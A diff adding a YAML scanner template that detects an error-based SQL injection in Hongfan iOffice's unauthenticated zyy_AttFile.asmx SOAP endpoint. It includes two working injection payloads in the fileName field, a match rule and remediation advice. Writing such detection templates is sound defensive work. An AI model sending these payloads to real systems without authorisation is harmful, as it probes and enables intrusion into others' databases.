@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0511
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ioffice/prg/interface/zyy_AttFile.asmx
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      Soapaction: "http://tempuri.org/GetFileAtt"
+    PostData: <?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetFileAtt xmlns="http://tempuri.org/"><fileName>$v</fileName></GetFileAtt></soap:Body></soap:Envelope>
+    AdditionalParams: $v=1' AND 1=CONVERT(int,0x74737374657374313233)--
+    Remark: SOAP GetFileAtt 的 fileName 拼接 CONVERT 溢出标记（带引号闭合形态，$var 承载）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /ioffice/prg/interface/zyy_AttFile.asmx
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      Soapaction: "http://tempuri.org/GetFileAtt"
+    PostData: <?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetFileAtt xmlns="http://tempuri.org/"><fileName>$w</fileName></GetFileAtt></soap:Body></soap:Envelope>
+    AdditionalParams: $w=1 AND 1=CONVERT(int,0x74737374657374313233)
+    Remark: SOAP GetFileAtt 的 fileName 拼接 CONVERT 溢出标记（数值上下文闭合形态，$var 承载）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: match
+    Content: (?i)(0x74737374657374313233|Conversion failed)
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 红帆OA zyy_AttFile.asmx SQL注入
+    Description: |-
+      红帆 iOffice 的 /ioffice/prg/interface/zyy_AttFile.asmx SOAP 接口（未鉴权）的 fileName
+      参数直接拼进 SQL（MSSQL）：注入 CONVERT(int,<10字节十六进制>) 触发整型溢出错误，错误信息携带
+      该十六进制标记。
+      （**报错标记判定**）：响应命中 0x74737374657374313233（tsstest123 的十六进制）或
+      Conversion failed 即判定。已知边界：非 MSSQL 后端漏报；SOAP 错误被包装时特征仍应在 body 中。
+    Solution: 升级红帆 iOffice 到官方修复版本；fileName 参数化查询；asmx 接口增加鉴权。
+    AffectedProducts: 红帆 iOffice（.NET OA）
+  en:
+    Name: Hongfan iOffice zyy_AttFile.asmx SQL Injection
+    Description: |-
+      The /ioffice/prg/interface/zyy_AttFile.asmx SOAP endpoint of Hongfan iOffice (unauthenticated)
+      concatenates the fileName parameter into SQL (MSSQL): injecting CONVERT(int,<10-byte hex>) triggers an
+      integer-overflow error carrying the hex marker.
+      Judgment basis (**error marker judgment**): the response matching 0x74737374657374313233 (hex of
+      tsstest123) or Conversion failed confirms it.
+      Known limitations: non-MSSQL backends miss; SOAP-wrapped faults still carry the signature in the body.
+    Solution: Upgrade Hongfan iOffice to the official fixed version; parameterize fileName; add authentication to the asmx endpoint.
+    AffectedProducts: Hongfan iOffice (.NET OA)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
